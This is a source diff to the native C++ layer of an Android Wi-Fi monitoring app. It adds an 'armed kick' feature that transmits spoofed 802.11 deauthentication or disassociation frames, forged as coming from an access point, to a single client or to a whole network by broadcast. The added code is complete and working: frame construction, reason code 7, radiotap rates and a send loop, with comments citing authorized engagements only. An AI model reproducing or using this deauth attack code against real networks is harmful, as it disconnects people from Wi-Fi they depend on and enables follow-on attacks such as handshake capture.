@@ -35,6 +35,9 @@
 #include "UsbOpen.h"
 #include "WiFiDriver.h"
 #include "logger.h"
+#include "RadiotapBuilder.h"
+#include "TxMode.h"
+#include "sta/Dot11.h"
 
 namespace {
 
@@ -48,7 +51,7 @@ enum Stat {
     BEACON_CH_MATCH, BEACON_CH_OTHER, DEVICES, NO_RSSI, PCAP_BYTES, PCAP_TRUNCATED,
     EAPOL_KEY_FRAMES, BFI_VHT_FRAMES, BFI_HE_FRAMES, BFI_LINKS,
     HUNT_FRAMES, HUNT_WITH_RSSI,
-    DEAUTH, DISASSOC, DEAUTH_BROADCAST,
+    DEAUTH, DISASSOC, DEAUTH_BROADCAST, KICK_FRAMES,
     STAT_COUNT
 };
 
@@ -99,6 +102,16 @@ constexpr long long MAX_PCAP_BYTES = 200LL * 1024 * 1024;
 std::mutex g_threat_mu;
 std::deque<std::string> g_threat_buf;
 constexpr size_t THREAT_BUF_MAX = 1000;
+// ⚡ Armed kick (active net ops, docs/net-ops-threats.md): spoofed
+// deauth/disassoc "from" an AP to one client or its whole BSS, built with
+// devourer's station core and sent through the same claimed handle the RX
+// loop runs on (the InitWrite + StartRxLoop pattern sta_client proves on
+// air). Authorized engagements only — DISCLAIMER.md.
+std::atomic<bool> g_tx_armed{false};
+IRadio *g_radio = nullptr;  // set while a capture runs; kick() refuses before that
+std::mutex g_kick_mu;
+uint16_t g_kick_seq = 0;
+std::vector<uint8_t> g_rt_24, g_rt_5;  // NOACK radiotap: 1M CCK / 6M OFDM
 
 void put32(FILE *f, uint32_t v) { std::fwrite(&v, sizeof v, 1, f); }
 
@@ -735,6 +748,7 @@ std::string runProbe(int fd, const std::string &lockDir, const std::vector<int> 
         libusb_exit(ctx);
         return "devourer has no driver for this chip (this build: Jaguar1 = 8812AU/8811AU/8821AU/8814AU)";
     }
+    g_radio = radio.get();
 
     g_stats[STAGE] = 4;
     const SelectedChannel first{static_cast<uint8_t>(channels[0]), 0, CHANNEL_WIDTH_20};
@@ -746,7 +760,19 @@ std::string runProbe(int fd, const std::string &lockDir, const std::vector<int> 
     std::atomic<bool> rxDone{false};
     std::thread rx([&]() {
         try {
-            radio->Init(onFrame, first);
+            // InitWrite (TX bring-up) + StartRxLoop: monitor RX and the armed
+            // kick share one claimed handle, the pattern devourer's sta_client
+            // proves on air. Kick stays refused until InitWrite returned.
+            radio->InitWrite(first);
+            {
+                std::lock_guard<std::mutex> kl(g_kick_mu);
+                g_rt_24 = devourer::build_stream_radiotap(devourer::parse_tx_mode_str("1M"));
+                g_rt_5 = devourer::build_stream_radiotap(devourer::parse_tx_mode_str("6M"));
+                g_kick_seq = 0;
+            }
+            g_tx_armed = true;
+            trace("TX armed (kick ready)");
+            radio->StartRxLoop(onFrame);
         } catch (const std::exception &e) {
             rxError = e.what();
         }
@@ -833,6 +859,8 @@ std::string runProbe(int fd, const std::string &lockDir, const std::vector<int> 
     radio->StopRxLoop();
     rx.join();
     if (rxError.empty() && g_stats[TOTAL] == 0) rxError = "RX loop ended without receiving any frame";
+    g_tx_armed = false;
+    g_radio = nullptr;
     radio.reset();  // device (and its in-flight transfers) must die before libusb
     libusb_release_interface(handle, 0);
     libusb_close(handle);  // closes libusb's wrapper; Android still owns the fd
@@ -978,6 +1006,52 @@ Java_com_whyfi_app_usbmon_UsbMonitorNative_threatEvents(JNIEnv *env, jobject) {
         g_threat_buf.clear();
     }
     return newStringUtf8Bytes(env, out);
+}
+
+// ⚡ Armed kick: [count] spoofed deauth (or disassoc) frames "from" apMac,
+// to clientMac or the whole BSS when empty. Reason 7 ("class 3 frame from
+// a nonassociated station") like the common attack tools; NOACK radiotap —
+// this radio is not addr2, so nobody ACKs it anyway. 1M CCK on 2.4 GHz for
+// the link budget, 6M OFDM elsewhere. Returns frames sent, or -1 when no
+// capture is running / TX never armed.
+extern "C" JNIEXPORT jint JNICALL
+Java_com_whyfi_app_usbmon_UsbMonitorNative_kick(JNIEnv *env, jobject, jstring apStr, jstring clientStr,
+                                                jint count, jboolean disassoc) {
+    const std::string apS = jstr(env, apStr), clS = jstr(env, clientStr);
+    if (!g_running.load() || !g_tx_armed.load() || !g_radio || count <= 0) return -1;
+    uint8_t ap[6], client[6];
+    unsigned v[6];
+    if (apS.size() < 17 || std::sscanf(apS.c_str(), "%x:%x:%x:%x:%x:%x", &v[0], &v[1], &v[2], &v[3], &v[4], &v[5]) != 6)
+        return -1;
+    for (int i = 0; i < 6; i++) ap[i] = static_cast<uint8_t>(v[i]);
+    if (clS.size() >= 17 && std::sscanf(clS.c_str(), "%x:%x:%x:%x:%x:%x", &v[0], &v[1], &v[2], &v[3], &v[4], &v[5]) == 6)
+        for (int i = 0; i < 6; i++) client[i] = static_cast<uint8_t>(v[i]);
+    else
+        for (int i = 0; i < 6; i++) client[i] = 0xff;  // whole BSS
+    const int ch = static_cast<int>(g_stats[CURRENT_CHANNEL].load());
+    int sent = 0;
+    {
+        std::lock_guard<std::mutex> kl(g_kick_mu);
+        const std::vector<uint8_t> &rt = (ch >= 1 && ch <= 14) ? g_rt_24 : g_rt_5;
+        for (int i = 0; i < count && !g_stop.load(); i++) {
+            std::vector<uint8_t> f = devourer::sta::mgmt_hdr(
+                disassoc == JNI_TRUE ? devourer::sta::kFcDisassoc : devourer::sta::kFcDeauth,
+                client, ap, ap);
+            devourer::sta::put_le16(f, 7);
+            devourer::sta::assign_seq(f, g_kick_seq++);
+            std::vector<uint8_t> pkt;
+            pkt.reserve(rt.size() + f.size());
+            pkt.insert(pkt.end(), rt.begin(), rt.end());
+            pkt.insert(pkt.end(), f.begin(), f.end());
+            if (!g_radio->send_packet(pkt.data(), pkt.size())) break;
+            sent++;
+        }
+    }
+    g_stats[KICK_FRAMES] += sent;
+    if (sent > 0)
+        trace("kick: " + std::to_string(sent) + " " + (disassoc == JNI_TRUE ? "disassoc" : "deauth") +
+              " from " + apS + " to " + (clS.empty() ? "the whole BSS" : clS) + " on channel " + std::to_string(ch));
+    return sent;
 }
 
 // Hunt target as "aa:bb:cc:dd:ee:ff" (empty ends the hunt) and the channel
